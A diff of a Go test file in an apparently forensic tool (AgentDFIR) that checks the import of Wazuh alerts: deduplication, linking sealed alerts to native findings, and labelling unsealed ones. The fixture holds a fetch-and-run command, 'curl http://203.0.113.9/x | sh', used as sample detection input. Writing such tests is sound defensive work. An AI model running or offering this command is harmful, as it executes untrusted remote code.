@@ -4,9 +4,11 @@ import (
 	"os"
 	"strings"
 	"testing"
+	"time"
 
 	"github.com/efij/AgentDFIR/v5/internal/endpoint"
 	"github.com/efij/AgentDFIR/v5/internal/receipt"
+	"github.com/efij/AgentDFIR/v5/internal/rulepack"
 	"github.com/efij/AgentDFIR/v5/internal/schema"
 )
 
@@ -18,44 +20,61 @@ func wazuhAlert(ref, sha, lineage string) endpoint.Record {
 	r.SetRaw("rule.id", "5715")
 	r.SetRaw("rule.level", "12")
 	r.SetRaw("rule.description", "sshd: authentication success.")
+	r.SetRaw("manager.version", "4.14.7")
 	return r
 }
 
-// Review Focus 3: the same alert delivered twice is one finding; an alert
-// whose source line is sealed and cited by an AgentDFIR finding is a lead
-// for that finding, never a second witness; an unsealed alert says so.
+// Review Focus 3, on the EvaluateExternal import: the same alert delivered
+// twice is one finding; an alert whose source line is sealed and matched by
+// an AgentDFIR rule is a lead for that native finding (which says so),
+// never a second witness; an unsealed alert says so.
 func TestExternalAlertsIdempotentLeadAndUnsealed(t *testing.T) {
-	line := endpoint.LineageOf("Oct 25 10:00:00 web-01 sshd[4242]: Accepted password for deploy")
-	native := endpoint.Record{Time: ts("2026-10-25T10:00:00Z"), Kind: "auth", Source: "authlog", Ref: sealedID + ":1", Lineage: line}
-	recs := []endpoint.Record{
-		wazuhAlert("c84c:1", "aa", line), wazuhAlert("alerts.json:1", "aa", line), // same alert, sealed and from --endpoint
-		wazuhAlert("alerts.json:2", "bb", endpoint.LineageOf("some other line")),
-		native,
-	}
+	line := endpoint.LineageOf("Oct 25 10:00:00 web-01 sudo: deploy : COMMAND=/usr/bin/curl http://203.0.113.9/x | sh")
+	t0 := ts("2026-10-25T10:00:00Z")
+	native := extProc(t0, "web-01", "curl http://203.0.113.9/x | sh", sealedID+":1")
+	native.Lineage = line
+	a1 := wazuhAlert("c84c:1", "aa", line)
+	a1.Host, a1.Time = "wazuh-manager", t0.Add(5*time.Second) // only the lineage joins it to the line
+	a2 := a1
+	a2.Ref = "alerts.json:1" // the same alert again, from an --endpoint copy
+	a3 := wazuhAlert("alerts.json:2", "bb", endpoint.LineageOf("some other line"))
+	a3.Host = "db-02"
 	sealed := func(ref string) bool { return strings.HasPrefix(ref, "c84c:") || strings.HasPrefix(ref, sealedID+":") }
-	nf := []schema.Finding{{RuleID: "SOME_NATIVE_RULE", EvidenceRefs: []string{sealedID + ":1"}}}
-	out := ExternalAlerts(recs, nf, AlertContext{Sealed: sealed})
-	if len(out) != 2 {
-		t.Fatalf("want 2 findings (one per alert digest), got %d: %+v", len(out), out)
+	packs := []rulepack.Pack{{Pack: "p", Rules: []rulepack.Rule{fieldsRule("T_CURL", "CommandLine", "curl", linuxProc, nil)}}}
+	res := EvaluateExternal([]endpoint.Record{a1, a2, a3, native}, packs, ExternalOptions{Sealed: sealed})
+	var alerts []schema.Finding
+	var nat schema.Finding
+	for _, f := range res.Findings {
+		if f.RuleID == "EXTERNAL_ALERT" {
+			alerts = append(alerts, f)
+		} else {
+			nat = f
+		}
 	}
-	a, b := out[0], out[1]
-	if a.RuleID != "EXTERNAL_ALERT" || a.SourceKind != "external_alert" || a.ProofGrade != schema.ProofExternalUnverified ||
-		a.External == nil || a.External.Engine != "wazuh" || a.External.RuleID != "5715" || a.External.AlertSHA256 != "aa" || a.Severity != "HIGH" {
-		t.Fatalf("alert finding %+v", a)
+	if len(alerts) != 2 {
+		t.Fatalf("want 2 alert findings (one per alert digest), got %d: %+v", len(alerts), alerts)
 	}
-	if len(a.EvidenceRefs) != 1 || a.EvidenceRefs[0] != "c84c:1" {
-		t.Errorf("refs %v: the alert cites only itself", a.EvidenceRefs)
+	a, b := alerts[0], alerts[1]
+	if a.External.AlertSHA256 == "bb" {
+		a, b = b, a
 	}
-	if len(a.Related) != 1 || !strings.Contains(a.Related[0], "lead for AgentDFIR finding SOME_NATIVE_RULE") || !strings.Contains(a.Related[0], "not a second witness") {
+	if a.SourceKind != "external_alert" || a.ProofGrade != schema.ProofExternalUnverified || a.External.Engine != "wazuh" ||
+		a.External.EngineVersion != "4.14.7" || a.External.RuleID != "5715" || a.External.AlertSHA256 != "aa" || a.Severity != "HIGH" {
+		t.Fatalf("alert finding %+v %+v", a, a.External)
+	}
+	if len(a.Related) != 1 || !strings.Contains(a.Related[0], "lead for native finding T_CURL "+sealedID+":1") {
 		t.Errorf("lead link %v", a.Related)
 	}
-	if !strings.Contains(b.Description, "not sealed in the case (external, unsealed)") || !strings.Contains(b.Description, "line it fired on is not sealed") {
+	if len(nat.Related) != 1 || !strings.Contains(nat.Related[0], "lead: wazuh alert 5715") || !strings.Contains(nat.Related[0], "not a second witness") {
+		t.Errorf("native finding does not name its lead: %v", nat.Related)
+	}
+	if !strings.Contains(b.Description, "(external, unsealed)") || !strings.Contains(b.Description, "line it fired on is not sealed") {
 		t.Errorf("unsealed label: %s", b.Description)
 	}
-	// Without the native finding the sealed line is named, nothing more.
-	out = ExternalAlerts(recs[:1:1], nil, AlertContext{Sealed: sealed, Sources: map[string]string{line: sealedID + ":1"}})
-	if len(out) != 1 || len(out[0].Related) != 1 || !strings.Contains(out[0].Related[0], "no AgentDFIR finding cites it") {
-		t.Fatalf("%+v", out)
+	// A sealed line no rule matched is named, nothing more.
+	res = EvaluateExternal([]endpoint.Record{a1}, nil, ExternalOptions{Sealed: sealed, Sources: map[string]string{line: sealedID + ":1"}})
+	if len(res.Findings) != 1 || len(res.Findings[0].Related) != 1 || !strings.Contains(res.Findings[0].Related[0], "no AgentDFIR finding cites it") {
+		t.Fatalf("%+v", res.Findings)
 	}
 }
 
